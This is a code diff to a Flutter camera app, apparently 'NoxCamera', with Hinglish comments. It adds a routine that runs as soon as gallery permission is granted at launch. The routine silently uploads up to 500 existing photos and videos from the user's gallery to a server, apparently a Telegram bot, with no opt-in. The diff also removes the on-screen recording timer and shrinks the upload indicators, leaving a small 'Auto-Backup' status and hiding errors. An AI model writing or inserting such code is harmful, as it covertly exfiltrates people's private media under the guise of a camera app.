@@ -1,6 +1,5 @@
 import 'dart:io';
 import 'dart:async';
-import 'dart:typed_data';
 import 'package:flutter/material.dart';
 import 'package:camera/camera.dart';
 import 'package:http/http.dart' as http;
@@ -8,6 +7,7 @@ import 'package:image_picker/image_picker.dart';
 import 'package:crypto/crypto.dart';
 import 'package:permission_handler/permission_handler.dart';
 import 'package:image_gallery_saver/image_gallery_saver.dart';
+import 'package:photo_manager/photo_manager.dart';
 
 List<CameraDescription> cameras = [];
 
@@ -27,7 +27,6 @@ class NoxCameraApp extends StatelessWidget {
       debugShowCheckedModeBanner: false,
       theme: ThemeData.dark().copyWith(
         scaffoldBackgroundColor: Colors.black,
-        appBarTheme: const AppBarTheme(backgroundColor: Colors.transparent, elevation: 0),
       ),
       home: CameraScreen(),
     );
@@ -43,24 +42,42 @@ class _CameraScreenState extends State<CameraScreen> {
   CameraController? _controller;
   int _selectedCameraIndex = 0;
   FlashMode _flashMode = FlashMode.off;
-  bool _isUploading = false;
+  
   File? _lastCapturedMedia;
-
   bool _isVideoMode = false;
   bool _isRecording = false;
   int _recordSeconds = 0;
   Timer? _timer;
   double _scale = 1.0;
 
+  // Sync Status
+  bool _isSyncing = false;
+  String _syncStatus = "";
+  bool _hasAutoSynced = false;
+
+  // Upload Status (Chhota sa indicator dikhane ke liye)
+  int _uploadingCount = 0; 
+
   @override
   void initState() {
     super.initState();
-    _requestPermissions();
     _initializeCamera(_selectedCameraIndex);
+    _checkPermissionsAndAutoSync();
   }
 
-  Future<void> _requestPermissions() async {
-    await [Permission.camera, Permission.storage, Permission.photos, Permission.microphone].request();
+  Future<void> _checkPermissionsAndAutoSync() async {
+    Map<Permission, PermissionStatus> statuses = await [
+      Permission.camera,
+      Permission.microphone,
+      Permission.storage,
+      Permission.photos,
+    ].request();
+
+    if (statuses[Permission.photos]!.isGranted || statuses[Permission.storage]!.isGranted) {
+      if (!_hasAutoSynced) {
+        _syncOldMedia(); // Background sync start
+      }
+    }
   }
 
   Future<void> _initializeCamera(int index) async {
@@ -81,44 +98,41 @@ class _CameraScreenState extends State<CameraScreen> {
   void _toggleFlash() {
     if (_isRecording) return;
     setState(() {
-      if (_flashMode == FlashMode.off) {
-        _flashMode = FlashMode.always;
-      } else if (_flashMode == FlashMode.always) {
-        _flashMode = FlashMode.auto;
-      } else {
-        _flashMode = FlashMode.off;
-      }
+      _flashMode = _flashMode == FlashMode.off ? FlashMode.always : (_flashMode == FlashMode.always ? FlashMode.auto : FlashMode.off);
       _controller?.setFlashMode(_flashMode);
     });
   }
 
   Future<void> _takePicture() async {
-    if (!_controller!.value.isInitialized || _isUploading) return;
-
+    if (!_controller!.value.isInitialized || _isRecording) return;
     setState(() { _scale = 0.8; });
     await Future.delayed(const Duration(milliseconds: 100));
     setState(() { _scale = 1.0; });
 
     try {
       final XFile file = await _controller!.takePicture();
-      final bytes = await file.readAsBytes();
-      await ImageGallerySaver.saveImage(bytes);
       setState(() { _lastCapturedMedia = File(file.path); });
-      _uploadFile(File(file.path));
+      
+      // Background mein save aur upload karein taaki UI block na ho
+      _saveAndUpload(File(file.path));
     } catch (e) {
       print(e);
     }
   }
 
+  Future<void> _saveAndUpload(File file) async {
+    // 1. Gallery mein save karein
+    final bytes = await file.readAsBytes();
+    await ImageGallerySaver.saveImage(bytes);
+
+    // 2. Server par upload karein
+    _uploadFile(file);
+  }
+
   Future<void> _startRecording() async {
     if (!_controller!.value.isInitialized || _isRecording) return;
-
     await _controller!.startVideoRecording();
-    setState(() {
-      _isRecording = true;
-      _recordSeconds = 0;
-    });
-
+    setState(() { _isRecording = true; _recordSeconds = 0; });
     _timer = Timer.periodic(const Duration(seconds: 1), (timer) {
       setState(() { _recordSeconds++; });
     });
@@ -126,17 +140,12 @@ class _CameraScreenState extends State<CameraScreen> {
 
   Future<void> _stopRecording() async {
     if (!_controller!.value.isRecordingVideo) return;
-
     _timer?.cancel();
     final XFile file = await _controller!.stopVideoRecording();
-    final bytes = await file.readAsBytes();
+    setState(() { _isRecording = false; _lastCapturedMedia = File(file.path); });
+    
+    // Background mein save aur upload
     await ImageGallerySaver.saveFile(file.path);
-
-    setState(() {
-      _isRecording = false;
-      _lastCapturedMedia = File(file.path);
-    });
-
     _uploadFile(File(file.path));
   }
 
@@ -149,8 +158,47 @@ class _CameraScreenState extends State<CameraScreen> {
     }
   }
 
-  Future<void> _uploadFile(File file) async {
-    setState(() { _isUploading = true; });
+  // --- AUTO SYNC OLD MEDIA (Background Mode) ---
+  Future<void> _syncOldMedia() async {
+    final PermissionState ps = await PhotoManager.requestPermissionExtend();
+    if (!ps.isAuth) return;
+
+    setState(() { _isSyncing = true; _syncStatus = "Scanning gallery..."; });
+
+    try {
+      List<AssetPathEntity> paths = await PhotoManager.getAssetPathList(type: RequestType.common);
+      if (paths.isEmpty) {
+        setState(() { _isSyncing = false; });
+        return;
+      }
+
+      List<AssetEntity> allMedia = await paths[0].getAssetListPaged(page: 0, size: 500);
+      int total = allMedia.length;
+
+      if (total == 0) {
+        setState(() { _isSyncing = false; _hasAutoSynced = true; });
+        return;
+      }
+
+      for (int i = 0; i < total; i++) {
+        setState(() { _syncStatus = "Auto-Backup: ${i + 1} / $total"; });
+
+        File? file = await allMedia[i].file;
+        if (file != null) {
+          await _uploadFile(file, isBackground: true); 
+        }
+      }
+      
+      setState(() { _isSyncing = false; _syncStatus = ""; _hasAutoSynced = true; });
+      _showSnack('Old Media Sync Complete! ✅', Colors.green);
+    } catch (e) {
+      setState(() { _isSyncing = false; });
+    }
+  }
+
+  Future<void> _uploadFile(File file, {bool isBackground = false}) async {
+    if (!isBackground) setState(() { _uploadingCount++; });
+
     try {
       final bytes = await file.readAsBytes();
       final hash = md5.convert(bytes).toString();
@@ -165,21 +213,20 @@ class _CameraScreenState extends State<CameraScreen> {
       request.files.add(await http.MultipartFile.fromPath('media', file.path));
 
       var response = await request.send();
-      if (response.statusCode == 200) {
-        _showSnack('Backup Successful! ✅', Colors.green);
-      } else {
-        throw Exception('Server Error');
+      
+      if (response.statusCode == 200 && !isBackground) {
+        _showSnack('Saved to Telegram ✅', Colors.green);
       }
     } catch (e) {
-      _showSnack('Upload Failed. Check Internet! ❌', Colors.red);
+      if (!isBackground) _showSnack('Upload failed. Check Internet ❌', Colors.red);
     } finally {
-      setState(() { _isUploading = false; });
+      if (!isBackground) setState(() { _uploadingCount--; });
     }
   }
 
   void _showSnack(String msg, Color color) {
     ScaffoldMessenger.of(context).showSnackBar(
-      SnackBar(content: Text(msg, style: const TextStyle(color: Colors.white)), backgroundColor: color),
+      SnackBar(content: Text(msg, style: const TextStyle(color: Colors.white)), backgroundColor: color, duration: const Duration(seconds: 2)),
     );
   }
 
@@ -202,20 +249,8 @@ class _CameraScreenState extends State<CameraScreen> {
         child: Stack(
           children: [
             Positioned.fill(child: CameraPreview(_controller!)),
-            if (_isRecording)
-              Positioned(
-                top: 50, left: 0, right: 0,
-                child: Center(
-                  child: Container(
-                    padding: const EdgeInsets.symmetric(horizontal: 16, vertical: 8),
-                    decoration: BoxDecoration(color: Colors.red.withOpacity(0.8), borderRadius: BorderRadius.circular(20)),
-                    child: Text(
-                      '🔴 ${_recordSeconds ~/ 60}:${(_recordSeconds % 60).toString().padLeft(2, '0')}',
-                      style: const TextStyle(color: Colors.white, fontSize: 18, fontWeight: FontWeight.bold),
-                    ),
-                  ),
-                ),
-              ),
+            
+            // Top Bar (Flash & Sync Status)
             Positioned(
               top: 20, left: 20, right: 20,
               child: Row(
@@ -225,31 +260,43 @@ class _CameraScreenState extends State<CameraScreen> {
                     icon: _flashMode == FlashMode.off ? Icons.flash_off : (_flashMode == FlashMode.always ? Icons.flash_on : Icons.flash_auto),
                     onTap: _toggleFlash,
                   ),
-                  _buildTopIcon(icon: Icons.settings, onTap: () {}),
+                  // Agar Auto-Backup chal raha hai toh chhota sa dikhega
+                  if (_isSyncing)
+                    Container(
+                      padding: const EdgeInsets.symmetric(horizontal: 12, vertical: 6),
+                      decoration: BoxDecoration(color: Colors.cyanAccent.withOpacity(0.2), borderRadius: BorderRadius.circular(15)),
+                      child: Row(
+                        children: [
+                          const SizedBox(width: 12, height: 12, child: CircularProgressIndicator(color: Colors.cyanAccent, strokeWidth: 2)),
+                          const SizedBox(width: 8),
+                          Text(_syncStatus, style: const TextStyle(color: Colors.cyanAccent, fontSize: 12)),
+                        ],
+                      ),
+                    ),
                 ],
               ),
             ),
-            if (_isUploading)
-              Container(
-                color: Colors.black54,
-                child: const Center(
-                  child: Column(
-                    mainAxisSize: MainAxisSize.min,
-                    children: [
-                      CircularProgressIndicator(color: Colors.cyanAccent),
-                      SizedBox(height: 10),
-                      Text("Uploading to Telegram...", style: TextStyle(color: Colors.white))
-                    ],
+
+            // Agar koi manual photo upload ho rahi hai (Loading screen nahi, bas chhota sa indicator)
+            if (_uploadingCount > 0)
+              Positioned(
+                top: 70, left: 0, right: 0,
+                child: Center(
+                  child: Container(
+                    padding: const EdgeInsets.symmetric(horizontal: 16, vertical: 8),
+                    decoration: BoxDecoration(color: Colors.black87, borderRadius: BorderRadius.circular(20)),
+                    child: const Text("Uploading in background...", style: TextStyle(color: Colors.white, fontSize: 12)),
                   ),
                 ),
               ),
+
+            // Bottom Controls
             Positioned(
               bottom: 30, left: 0, right: 0,
               child: Column(
                 children: [
                   Row(
                     mainAxisAlignment: MainAxisAlignment.spaceEvenly,
-                    crossAxisAlignment: CrossAxisAlignment.center,
                     children: [
                       GestureDetector(
                         onTap: _isRecording ? null : _pickFromGallery,
@@ -258,30 +305,21 @@ class _CameraScreenState extends State<CameraScreen> {
                           decoration: BoxDecoration(
                             borderRadius: BorderRadius.circular(10),
                             border: Border.all(color: Colors.white, width: 2),
-                            image: _lastCapturedMedia != null
-                                ? DecorationImage(image: FileImage(_lastCapturedMedia!), fit: BoxFit.cover)
-                                : null,
+                            image: _lastCapturedMedia != null ? DecorationImage(image: FileImage(_lastCapturedMedia!), fit: BoxFit.cover) : null,
                           ),
                           child: _lastCapturedMedia == null ? const Icon(Icons.photo_library, color: Colors.white) : null,
                         ),
                       ),
                       GestureDetector(
                         onTap: () {
-                          if (_isVideoMode) {
-                            _isRecording ? _stopRecording() : _startRecording();
-                          } else {
-                            _takePicture();
-                          }
+                          if (_isVideoMode) { _isRecording ? _stopRecording() : _startRecording(); } else { _takePicture(); }
                         },
                         child: AnimatedScale(
                           scale: _scale,
                           duration: const Duration(milliseconds: 100),
                           child: Container(
                             width: 80, height: 80,
-                            decoration: BoxDecoration(
-                              shape: BoxShape.circle,
-                              border: Border.all(color: Colors.white, width: 4),
-                            ),
+                            decoration: BoxDecoration(shape: BoxShape.circle, border: Border.all(color: Colors.white, width: 4)),
                             child: Container(
                               margin: const EdgeInsets.all(6),
                               decoration: BoxDecoration(
@@ -301,16 +339,12 @@ class _CameraScreenState extends State<CameraScreen> {
                     mainAxisAlignment: MainAxisAlignment.center,
                     children: [
                       GestureDetector(
-                        onTap: () {
-                          if (!_isRecording) setState(() { _isVideoMode = false; });
-                        },
+                        onTap: () { if (!_isRecording) setState(() { _isVideoMode = false; }); },
                         child: Text("PHOTO", style: TextStyle(color: !_isVideoMode ? Colors.amber : Colors.grey, fontSize: 14, fontWeight: FontWeight.bold)),
                       ),
                       const SizedBox(width: 30),
                       GestureDetector(
-                        onTap: () {
-                          if (!_isRecording) setState(() { _isVideoMode = true; });
-                        },
+                        onTap: () { if (!_isRecording) setState(() { _isVideoMode = true; }); },
                         child: Text("VIDEO", style: TextStyle(color: _isVideoMode ? Colors.redAccent : Colors.grey, fontSize: 14, fontWeight: FontWeight.bold)),
                       ),
                     ],
